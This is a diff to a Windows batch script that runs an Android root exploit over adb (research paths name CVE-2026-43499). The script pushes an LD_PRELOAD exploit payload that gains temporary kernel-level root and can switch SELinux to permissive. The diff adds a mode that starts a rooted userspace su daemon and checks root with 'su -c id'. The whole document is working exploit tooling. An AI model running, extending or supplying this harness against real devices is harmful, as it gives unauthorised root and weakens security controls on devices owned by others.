@@ -5,6 +5,7 @@ rem overlay + parked select() fops table, then a cred rewrite.
 rem
 rem   run-root.bat                    root the injected helper (self)
 rem   run-root.bat -r <package>       launch an app and root its process
+rem   run-root.bat -d                 start the userspace su daemon
 rem   run-root.bat -s <serial>        choose a device
 rem   run-root.bat -k                 keep the pushed payload
 rem   run-root.bat -h                 help
@@ -12,14 +13,16 @@ rem
 rem Self mode keeps SELinux Enforcing. App mode (-r) also sets permissive
 rem because the app's domain cannot otherwise reach protected paths; a
 rem reboot restores everything. Apps lose root when their process restarts.
-setlocal EnableExtensions
+setlocal EnableExtensions EnableDelayedExpansion
 set "ROOT=%~dp0"
 set "DEV_TMP=/data/local/tmp"
 set "PAYLOAD_NAME=lspriv-root.so"
 set "BIN=%ROOT%research\cve-2026-43499\attempt\exploit\preload.so"
+set "SU_BIN=%ROOT%research\cve-2026-43499\attempt\exploit\su"
 set "SERIAL="
 set "KEEP=0"
 set "ROOT_APP="
+set "DAEMON=0"
 
 :parse
 if "%~1"=="" goto ready
@@ -27,6 +30,8 @@ if /i "%~1"=="-s" goto arg_serial
 if /i "%~1"=="--serial" goto arg_serial
 if /i "%~1"=="-r" goto arg_app
 if /i "%~1"=="--root-app" goto arg_app
+if /i "%~1"=="-d" (set "DAEMON=1" & shift & goto parse)
+if /i "%~1"=="--daemon" (set "DAEMON=1" & shift & goto parse)
 if /i "%~1"=="-k" (set "KEEP=1" & shift & goto parse)
 if /i "%~1"=="--keep" (set "KEEP=1" & shift & goto parse)
 if /i "%~1"=="-h" goto usage
@@ -96,6 +101,7 @@ if errorlevel 1 (
     exit /b 1
 )
 
+if "%DAEMON%"=="1" goto run_daemon
 if not "%ROOT_APP%"=="" goto run_app
 
 echo ==^> run exploit ^(about a minute; temporary root^)
@@ -113,6 +119,42 @@ if errorlevel 1 (
     goto cleanup_fail
 )
 goto verify
+
+:run_daemon
+if not exist "%SU_BIN%" (
+    echo FAILED: su binary missing: %SU_BIN%
+    echo build it first:
+    echo   make -C research\cve-2026-43499\attempt\exploit NDK=%%NDK%%
+    exit /b 1
+)
+%ADB% push "%SU_BIN%" "%DEV_TMP%/su" >nul
+if errorlevel 1 (
+    echo FAILED: push su failed
+    exit /b 1
+)
+%ADB% shell "chmod 755 %DEV_TMP%/su" >nul 2>&1
+echo ==^> start userspace su daemon ^(the exploit roots the daemon process^)
+%ADB% shell "cd %DEV_TMP% && rm -f temp_su.sock su_daemon.log && LSPRIV_PERMISSIVE=1 LD_PRELOAD=./%PAYLOAD_NAME% setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &"
+set /a WAIT=0
+:wait_daemon
+%ADB% shell "test -S %DEV_TMP%/temp_su.sock" >nul 2>&1
+if not errorlevel 1 goto daemon_ready
+set /a WAIT+=1
+if %WAIT% GEQ 60 (
+    echo FAILED: su daemon socket did not appear
+    %ADB% shell "tail -5 %DEV_TMP%/su_daemon.log"
+    exit /b 1
+)
+timeout /t 2 /nobreak >nul
+goto wait_daemon
+:daemon_ready
+echo   socket ready
+echo ==^> verify
+%ADB% shell "cd %DEV_TMP% && ./su -c id"
+%ADB% shell "p=$(pidof su | cut -d' ' -f1); echo daemon pid=$p sid=$(cat /proc/$p/attr/current 2>/dev/null)"
+%ADB% shell getenforce
+echo OK: userspace su ready: %DEV_TMP%/su -c "id"
+exit /b 0
 
 :run_app
 echo ==^> launch %ROOT_APP%
@@ -187,6 +229,7 @@ exit /b 0
 echo Usage: run-root.bat [options]
 echo.
 echo   -r, --root-app ^<pkg^>  launch the app and root its process (permissive)
+echo   -d, --daemon          start the userspace su daemon
 echo   -s, --serial ^<SN^>     adb serial (needed when several devices are attached)
 echo   -k, --keep            keep the pushed payload on the device
 echo   -h, --help            this help
